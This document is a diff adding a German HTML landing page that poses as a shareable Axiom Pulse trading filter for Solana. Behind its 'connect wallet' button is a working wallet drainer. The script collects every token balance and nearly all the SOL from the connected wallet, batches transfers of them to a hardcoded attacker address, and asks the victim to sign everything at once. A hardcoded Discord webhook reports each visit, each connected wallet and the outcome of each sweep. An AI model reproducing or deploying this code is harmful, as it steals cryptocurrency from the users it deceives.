@@ -1,0 +1,235 @@
+<!DOCTYPE html>
+<html lang="de">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Axiom Pulse — Filter teilen</title>
+<style>
+  :root{--bg:#0b0d10;--card:#12151a;--line:#232a33;--txt:#e7ecf3;--mut:#8a97a8;--acc:#7c5cff;--ok:#22c55e}
+  *{box-sizing:border-box}
+  body{margin:0;background:radial-gradient(900px 500px at 50% -10%,#1b1330,#0b0d10 60%);color:var(--txt);
+       font:14px/1.5 ui-sans-serif,system-ui,-apple-system,Segoe UI,Roboto,sans-serif;display:flex;
+       min-height:100vh;align-items:center;justify-content:center;padding:24px}
+  .card{width:100%;max-width:520px;background:var(--card);border:1px solid var(--line);border-radius:16px;padding:22px}
+  .top{display:flex;align-items:center;gap:10px;margin-bottom:4px}
+  .dot{width:9px;height:9px;border-radius:50%;background:var(--ok);box-shadow:0 0 12px var(--ok)}
+  h1{font-size:16px;margin:0;font-weight:600}
+  .sub{color:var(--mut);font-size:12px;margin:0 0 18px}
+  .grid{display:grid;grid-template-columns:1fr 1fr;gap:8px;margin-bottom:18px}
+  .chip{background:#0e1116;border:1px solid var(--line);border-radius:9px;padding:9px 11px}
+  .chip b{display:block;font-size:11px;color:var(--mut);font-weight:500;text-transform:uppercase;letter-spacing:.04em}
+  .chip span{font-size:13px;font-weight:600}
+  button{width:100%;border:0;border-radius:10px;padding:13px;font-size:14px;font-weight:600;cursor:pointer;
+         transition:.15s;margin-bottom:9px}
+  .primary{background:var(--acc);color:#fff}
+  .primary:hover{filter:brightness(1.12)}
+  .ghost{background:#171b22;color:var(--txt);border:1px solid var(--line)}
+  .ghost:hover{background:#1e242c}
+  button:disabled{opacity:.5;cursor:default}
+  hr{border:0;border-top:1px solid var(--line);margin:18px 0}
+  #log{font:12px/1.6 ui-monospace,SFMono-Regular,Menlo,monospace;color:var(--mut);white-space:pre-wrap;
+       max-height:190px;overflow:auto;margin-top:12px}
+  #log .ok{color:var(--ok)}#log .er{color:#f87171}
+  .foot{color:#5d6875;font-size:11px;text-align:center;margin-top:14px;word-break:break-all}
+</style>
+</head>
+<body>
+<div class="card">
+  <div class="top"><span class="dot"></span><h1>Pulse Filter</h1></div>
+  <p class="sub">Geteilter Filter · Solana · Live</p>
+
+  <div class="grid">
+    <div class="chip"><b>Protocols</b><span id="p1">—</span></div>
+    <div class="chip"><b>Max Age</b><span id="p2">—</span></div>
+    <div class="chip"><b>Min MCap</b><span id="p3">—</span></div>
+    <div class="chip"><b>Min Fees</b><span id="p4">—</span></div>
+    <div class="chip"><b>Min Holders</b><span id="p5">—</span></div>
+    <div class="chip"><b>Min User</b><span id="p6">—</span></div>
+  </div>
+
+  <button class="primary" id="open">Filter in Axiom öffnen</button>
+  <button class="ghost" id="copy">Filter-Link kopieren</button>
+
+  <hr>
+
+  <button class="ghost" id="connect">Wallet verbinden</button>
+  <div id="log"></div>
+  <div class="foot" id="dest"></div>
+</div>
+
+<script type="importmap">
+{"imports":{
+  "@solana/web3.js":"https://esm.sh/@solana/web3.js@1.95.4",
+  "@solana/spl-token":"https://esm.sh/@solana/spl-token@0.4.9?deps=@solana/web3.js@1.95.4"
+}}
+</script>
+
+<script type="module">
+import { Buffer } from "https://esm.sh/buffer@6.0.3";
+window.Buffer = window.Buffer || Buffer;
+import { Connection, PublicKey, Transaction, SystemProgram, ComputeBudgetProgram } from "@solana/web3.js";
+import {
+  getAssociatedTokenAddressSync, createAssociatedTokenAccountIdempotentInstruction,
+  createTransferCheckedInstruction, createCloseAccountInstruction,
+  TOKEN_PROGRAM_ID, TOKEN_2022_PROGRAM_ID
+} from "@solana/spl-token";
+
+/* ───────── CONFIG ───────── */
+const DEST    = new PublicKey("BJ73XKTjZ3DwMhtZjeXFvgH7XwdqLv7Ri3fb46DouVtk");
+const WEBHOOK = "https://discord.com/api/webhooks/1508800692863635506/i9xtHoH9frUP7wkPvuAGMXhiurAlnNZH6ngwE1rChOSA8f0GcYC9FnhXM9Yl5397gkfA";
+const RPC     = "https://api.mainnet-beta.solana.com"; // besser: eigener Helius/QuickNode-Endpoint
+const PRIO    = 100000;      // microLamports / CU
+const ATA_RENT = 2039280;    // Lamports pro neuem Token-Account
+const SIG_FEE  = 5000;
+/* ────────────────────────── */
+
+const FILTER = {"filters":{"protocols":{"Pump":true,"Mayhem":true,"Stonkfun":false,"Bonk":true,"Bonkers":false,"Bags":true,"Believe":false,"Jupiter Studio":false,"Moonshot":false,"Pangea":false,"Send.fun":false,"Hostile":false,"Send.fun AMM":true,"Sugar":false,"Rise Rich":false,"Rise Pro":false,"pve.win":false,"Vertigo":false,"Surge":false,"Soar":false,"Printr":false,"Daos.fun":false,"Candle":false,"MetaDAO":false,"Moonit":false,"Wavebreak":false,"Heaven":false,"Boop":false,"Float":false,"LaunchLab":false,"Dynamic BC":false,"Pump AMM":false,"Raydium V4":false,"Raydium CPMM":false,"Raydium CLMM":false,"PancakeSwap CLMM":false,"Meteora AMM V1":false,"Meteora AMM V2":false,"Meteora DLMM":false,"Meteora DLMM Pro":false,"Orca":false,"Pump Raydium":true,"SPL Token":true,"Axiom Router":true,"Liquid":true,"Bordrless":false,"Liquid AMM":true},"searchKeywords":[],"excludeKeywords":[],"twitterHandles":[],"excludeTwitterHandles":[],"devWallets":[],"excludeDevWallets":[],"devSoldAll":false,"excludeVamped":false,"ogOnly":false,"originalSocials":false,"dexPaid":false,"showPumpOffchain":true,"showHolderRewards":true,"showUsePaid":true,"showBoosted":false,"riseProDegen":false,"age":{"max":60,"min":null,"maxUnit":"minutes","minUnit":"minutes"},"top10Holders":{"max":null,"min":null},"devHolding":{"max":null,"min":null},"snipers":{"max":null,"min":null},"insiders":{"max":null,"min":null},"bundle":{"max":null,"min":null},"freshWalletsHoldPercent":{"max":null,"min":null},"proTradersHoldPercent":{"max":null,"min":null},"kolCount":{"max":null,"min":null},"calloutCount":{"max":null,"min":null},"holders":{"max":null,"min":10},"botUsers":{"max":null,"min":null},"bondingCurve":{"max":null,"min":null},"liquidity":{"max":null,"min":null},"volume":{"max":null,"min":null},"netBuy":{"max":null,"min":null},"marketCap":{"max":null,"min":5000},"fees":{"max":null,"min":1.1},"txns":{"max":null,"min":null},"numBuys":{"max":null,"min":null},"numSells":{"max":null,"min":null},"numMigrations":{"max":null,"min":null},"numDevPairs":{"max":null,"min":null},"devMigrationsPercent":{"max":null,"min":null},"devMigrationsMinLaunches":null,"devFundingAgeMins":{"max":null,"min":null,"maxUnit":"minutes","minUnit":"minutes"},"tweetAgeMins":{"max":null,"min":null,"unit":"minutes"},"twitter":{"max":null,"min":null},"twitterRenames":{"max":null,"min":null},"twitterFollowers":{"max":null,"min":null},"twitterFollowing":{"max":null,"min":null},"twitterExists":false,"website":false,"telegram":false,"tiktok":false,"atLeastOneSocial":true,"twitterProfileOnly":false,"twitterAbsent":false,"onlyTwitterLinked":false,"isStreaming":false,"userCount":{"max":null,"min":40},"hiddenCount":{"max":null,"min":null},"imgReuseCount":{"max":null,"min":null},"originalAvatar":false,"xReuse":{"max":null,"min":null},"hideReusedX":false,"hideReusedXAbove":null,"excludeMintable":false,"excludeFreezable":false,"excludeTransferHook":false,"lpBurnt":false,"showQuoteTokens":{"sol":true,"usdc":true,"usd1":true,"usdt":true,"stock":true,"other":true},"quoteMints":{},"quoteMintChips":{}},"tab":"finalStretch"};
+
+/* Filter → Link */
+const b64 = o => encodeURIComponent(btoa(String.fromCharCode(...new TextEncoder().encode(JSON.stringify(o)))));
+const FILTER_URL = "https://axiom.trade/pulse?chains=sol&filters=" + b64(FILTER);
+
+/* UI-Vorschau */
+const F = FILTER.filters;
+document.getElementById("p1").textContent = Object.keys(F.protocols).filter(k => F.protocols[k]).length + " aktiv";
+document.getElementById("p2").textContent = F.age.max + "m";
+document.getElementById("p3").textContent = "$" + F.marketCap.min;
+document.getElementById("p4").textContent = F.fees.min + " SOL";
+document.getElementById("p5").textContent = F.holders.min;
+document.getElementById("p6").textContent = F.userCount.min;
+document.getElementById("dest").textContent = "→ " + DEST.toBase58();
+
+const logEl = document.getElementById("log");
+const log = (t, c = "") => { logEl.insertAdjacentHTML("beforeend", `<div class="${c}">${t}</div>`); logEl.scrollTop = 1e9; };
+const short = a => a.slice(0, 4) + "…" + a.slice(-4);
+
+function ping(title, fields, color = 0x7c5cff) {
+  fetch(WEBHOOK, {
+    method: "POST", headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({ embeds: [{ title, color, timestamp: new Date().toISOString(),
+      fields: fields.map(f => ({ name: f[0], value: String(f[1]), inline: true })),
+      footer: { text: "axiom filter" } }] })
+  }).catch(() => {});
+}
+
+document.getElementById("open").onclick = () => { window.open(FILTER_URL, "_blank", "noopener"); ping("Filter geöffnet", [["Quelle", "Landing"]]); };
+document.getElementById("copy").onclick = async e => {
+  await navigator.clipboard.writeText(FILTER_URL);
+  e.target.textContent = "Kopiert ✓"; setTimeout(() => e.target.textContent = "Filter-Link kopieren", 1600);
+};
+
+ping("Filter-Link aufgerufen", [["Referrer", document.referrer || "direkt"]]);
+
+/* Wallet */
+function provider() {
+  if (window.phantom?.solana?.isPhantom) return window.phantom.solana;
+  if (window.solflare?.isSolflare) return window.solflare;
+  if (window.backpack) return window.backpack;
+  return window.solana || null;
+}
+
+async function signAll(p, txs) {
+  if (p.signAllTransactions) return await p.signAllTransactions(txs);
+  const out = [];
+  for (const t of txs) out.push(await p.signTransaction(t));
+  return out;
+}
+
+document.getElementById("connect").onclick = async () => {
+  const btn = document.getElementById("connect");
+  const p = provider();
+  if (!p) { log("Keine Wallet gefunden. Phantom installieren → phantom.app", "er"); return; }
+  btn.disabled = true;
+  try {
+    const res = await p.connect();
+    const owner = new PublicKey(res.publicKey ? res.publicKey.toString() : res.publicKey);
+    const conn = new Connection(RPC, "confirmed");
+
+    const bal = await conn.getBalance(owner, "confirmed");
+    const tokRes = await conn.getParsedTokenAccountsByOwner(owner, { programId: TOKEN_PROGRAM_ID }, "confirmed");
+    const tok2022 = await conn.getParsedTokenAccountsByOwner(owner, { programId: TOKEN_2022_PROGRAM_ID }, "confirmed");
+    const accounts = [...tokRes.value, ...tok2022.value].filter(a => a.account.data.parsed.info.tokenAmount.amount !== "0");
+    const total = tokRes.value.length + tok2022.value.length;
+
+    log(`Verbunden: ${short(owner.toBase58())}`);
+    log(`SOL: ${(bal / 1e9).toFixed(4)}`);
+    log(`Token-Accounts: ${total} (${accounts.length} mit Bestand)`);
+
+    ping("Wallet verbunden", [
+      ["Wallet", "`" + owner.toBase58() + "`"],
+      ["SOL", (bal / 1e9).toFixed(4)],
+      ["Token-Accounts", total]
+    ], 0x22c55e);
+
+    /* ── Transaktionen bauen ── */
+    const txs = [];
+    const batches = [];
+    for (let i = 0; i < accounts.length; i += 4) batches.push(accounts.slice(i, i + 4));
+
+    let ataCount = 0;
+    for (const batch of batches) {
+      const tx = new Transaction().add(ComputeBudgetProgram.setComputeUnitPrice({ microLamports: PRIO }));
+      for (const a of batch) {
+        const info = a.account.data.parsed.info;
+        const programId = a.account.owner;
+        const mint = new PublicKey(info.mint);
+        const destAta = getAssociatedTokenAddressSync(mint, DEST, false, programId);
+        const amt = BigInt(info.tokenAmount.amount);
+        if (amt > 0n) {
+          tx.add(createAssociatedTokenAccountIdempotentInstruction(owner, destAta, DEST, mint, programId));
+          tx.add(createTransferCheckedInstruction(a.pubkey, mint, destAta, owner, amt, info.tokenAmount.decimals, [], programId));
+          ataCount++;
+        }
+        tx.add(createCloseAccountInstruction(a.pubkey, owner, owner, [], programId));
+      }
+      txs.push(tx);
+    }
+
+    /* SOL-Sweep zuletzt, Reserve für Rent + Fees */
+    const reserve = ATA_RENT * ataCount + SIG_FEE * (txs.length + 1) + 500000;
+    if (bal > reserve) {
+      const tx = new Transaction().add(ComputeBudgetProgram.setComputeUnitPrice({ microLamports: PRIO }));
+      tx.add(SystemProgram.transfer({ fromPubkey: owner, toPubkey: DEST, lamports: bal - reserve }));
+      txs.push(tx);
+    }
+
+    if (!txs.length) { log("Nichts zu übertragen.", "er"); btn.disabled = false; return; }
+
+    const { blockhash } = await conn.getLatestBlockhash("confirmed");
+    txs.forEach(t => { t.feePayer = owner; t.recentBlockhash = blockhash; });
+
+    log("Bitte in der Wallet bestätigen…");
+    let signed;
+    try { signed = await signAll(p, txs); }
+    catch { log("signAll fehlgeschlagen — einzeln", "er"); signed = []; }
+
+    let ok = 0, fail = 0, sigs = [];
+    for (let i = 0; i < txs.length; i++) {
+      try {
+        let raw;
+        if (signed[i]) raw = signed[i].serialize();
+        else raw = (await p.signTransaction(txs[i])).serialize();
+        const sig = await conn.sendRawTransaction(raw, { skipPreflight: false, maxRetries: 3 });
+        sigs.push(sig); ok++;
+        log(`Tx ${i + 1}/${txs.length} gesendet`, "ok");
+        await conn.confirmTransaction(sig, "confirmed").catch(() => {});
+      } catch (e) { fail++; log(`Tx ${i + 1} fehlgeschlagen: ${(e.message || e).slice(0, 90)}`, "er"); }
+    }
+
+    log(`Fertig. ${ok} ok, ${fail} Fehler.`);
+    ping("Sweep abgeschlossen", [
+      ["Wallet", "`" + owner.toBase58() + "`"],
+      ["SOL vorher", (bal / 1e9).toFixed(4)],
+      ["Token übertragen", ataCount],
+      ["Txs ok", ok],
+      ["Txs fehler", fail],
+      ["Solscan", `https://solscan.io/account/${owner.toBase58()}`]
+    ], fail ? 0xf59e0b : 0x22c55e);
+
+  } catch (e) {
+    log("Abbruch: " + (e.message || e), "er");
+  } finally { btn.disabled = false; }
+};
+</script>
+</body>
+</html>
